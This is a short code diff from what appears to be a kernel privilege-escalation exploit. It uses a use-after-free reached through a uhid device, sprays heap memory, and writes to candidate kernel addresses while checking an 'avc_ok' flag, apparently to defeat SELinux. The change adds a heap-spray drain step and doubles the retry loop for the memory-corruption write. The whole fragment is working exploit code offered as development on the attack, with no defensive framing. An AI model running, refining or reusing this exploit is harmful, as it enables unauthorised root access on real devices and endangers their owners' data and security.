@@ -936,6 +936,7 @@ static int direct_uaf_write_ex(unsigned long long target, long spray_n,
     }
     uhid_destroy(fd_t);
     build_direct_uaf(spray_buf, SPRAY_LEN, target, syn_zero);
+    spray_drain();
     spray_release();
     spray_setup();
     spray_spread(spray_n, spread_ms, spray_buf);
@@ -2275,7 +2276,7 @@ int main(int argc, char **argv) {
          * failed sweep stops instead of blindly re-firing. */
         for (int ci = (int)(rb.ncand > 4 ? 4 : rb.ncand) - 1;
              ci >= 0 && !avc_ok; ci--) {
-            for (int t = 0; t < 2 && !avc_ok; t++) {
+            for (int t = 0; t < 4 && !avc_ok; t++) {
                 (void)direct_uaf_write(rb.cand[ci] + 28, spray_n, spread_ms);
                 spray_drain();
                 if (write(go, "R", 1) != 1)
